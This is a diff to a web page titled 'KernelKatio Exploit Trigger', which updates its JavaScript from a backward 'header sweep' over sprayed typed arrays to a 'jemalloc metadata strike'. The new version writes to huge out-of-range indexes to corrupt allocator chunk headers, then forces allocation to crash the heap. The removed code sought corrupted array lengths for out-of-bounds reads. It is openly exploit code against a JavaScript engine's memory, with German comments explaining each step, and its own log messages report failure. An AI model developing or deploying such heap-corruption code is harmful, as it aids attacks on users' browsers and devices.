@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>KernelKatio Exploit Trigger v14.0 (Header Sweep)</title>
+    <title>KernelKatio Exploit Trigger v15.0 (Metadata Strike)</title>
     <style>
         body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; margin: 0; display: flex; flex-direction: column; min-height: 100vh; }
         #status { margin-top: 10px; font-size: 1.2em; color: #ff0; }
@@ -14,7 +14,7 @@
     </style>
 </head>
 <body onload="init()">
-    <h1 style="color: #f00;">KernelKatio Exploit Trigger v14.0</h1>
+    <h1 style="color: #f00;">KernelKatio Exploit Trigger v15.0</h1>
     <div id="status">Status: Initialization...</div>
     <div id="log">System Log initialized...</div>
     <div id="credits">❤️ Built by <span>KernelKatio</span> | Special thanks to <span>Dr. Senior</span> & <span>BreadJS</span> ❤️</div>
@@ -35,67 +35,52 @@
         }
 
         function init() {
-            statusEl.textContent = `Status: Header Sweep v14.0 (256 byte chunks)`;
-            uiLog(`--- BACKWARD HEADER SWEEP v14.0 ---`);
+            statusEl.textContent = `Status: Jemalloc Metadata Strike v15.0`;
+            uiLog(`--- JEMALLOC METADATA STRIKE v15.0 ---`);
 
             try {
-                // 1. Spray: Viele kleine Arrays (256 Bytes = 64 Uint32 Elemente)
-                let victims = [];
-                for (let i = 0; i < 5000; i++) {
-                    victims.push(new Uint32Array(64)); 
+                // 1. Wir allokieren ein paar Buffer, um den Heap zu stabilisieren
+                let spray = [];
+                for (let i = 0; i < 100; i++) {
+                    spray.push(new ArrayBuffer(256));
                 }
-                uiLog(`Phase 1: Sprayed 5000 Uint32Arrays of 256 bytes.`);
 
-                // 2. Der verwundbare Buffer
+                // 2. Unser verwundbarer Buffer
                 let vulnBuffer = new ArrayBuffer(256);
                 let vulnView32 = new Uint32Array(vulnBuffer);
                 
-                uiLog("Phase 2: Sweeping backwards to hit headers...");
+                uiLog("Phase 1: Targeting jemalloc chunk headers (-8 and -16 bytes)...");
 
-                let corrupted = false;
-
-                // 3. Sweep: Wir schreiben rückwärts bis zu 8 KB (-2048 Elemente)
-                for (let offset = 1; offset <= 2048; offset++) {
-                    let hugeIndex = 0xFFFFFFFF - (offset - 1);
-                    
+                // 3. Die gezielten Schläge auf die Metadaten
+                // Index 0xFFFFFFFF = -4 Bytes (Daten-Ende des Vorgängers)
+                // Index 0xFFFFFFFE = -8 Bytes (Jemalloc Size/Flags)
+                // Index 0xFFFFFFFC = -16 Bytes (Jemalloc Arena/Pointer)
+                
+                let targets = [0xFFFFFFFF, 0xFFFFFFFE, 0xFFFFFFFC];
+                
+                for (let i = 0; i < targets.length; i++) {
+                    let idx = targets[i];
                     try {
-                        // Wir schreiben 0xFFFFFFFF an die aktuelle Position
-                        vulnView32[hugeIndex] = 0xFFFFFFFF; 
+                        uiLog(`Writing 0xFFFFFFFF at index 0x${(idx>>>0).toString(16)}...`);
+                        vulnView32[idx] = 0xFFFFFFFF;
                     } catch (e) {
-                        break;
+                        uiLog(`Write failed: ${e.message}`, true);
                     }
-
-                    // 4. Check: Haben wir einen Header getroffen? (Alle 4 Schritte prüfen)
-                    if (offset % 4 === 0) {
-                        for (let i = 0; i < victims.length; i++) {
-                            if (victims[i].length !== 64) {
-                                uiLog(`!!! [LENGTH-CORRUPTED] !!!`, true);
-                                uiLog(`Hit at offset -${offset * 4} bytes.`, true);
-                                uiLog(`Array ${i} length is now: ${victims[i].length}`, true);
-                                
-                                // OOB Read triggern
-                                try {
-                                    let oob = victims[i][0x1000];
-                                    uiLog(`OOB Read succeeded! Value: 0x${oob.toString(16)}`, true);
-                                } catch (e) {
-                                    uiLog(`OOB Read threw: ${e.message}`, true);
-                                }
-                                corrupted = true;
-                                break;
-                            }
-                        }
-                    }
-                    if (corrupted) break;
                 }
 
-                if (!corrupted) {
-                    uiLog(`No corruption detected after sweeping 8 KB backwards.`, true);
-                    statusEl.textContent = `Status: Failed to hit header.`;
+                uiLog("Phase 2: Forcing Garbage Collection to trigger allocator panic...", true);
+                
+                // Erzwinge eine GC, damit jemalloc die korrupten Header parst
+                for (let i = 0; i < 10; i++) {
+                    let temp = new ArrayBuffer(1024 * 1024);
                 }
+
+                uiLog(`No crash. The chunk headers survived.`, true);
+                statusEl.textContent = `Status: Failed to crash jemalloc.`;
 
             } catch (e) {
                 const errMsg = (e && e.message) ? e.message : String(e);
-                uiLog(`CRITICAL ERROR: ${errMsg}`, true);
+                uiLog(`CRITICAL ERROR (Possible Crash/Hit): ${errMsg}`, true);
                 statusEl.textContent = `Status: EXPLOIT FAILED (${errMsg})`;
             }
         }
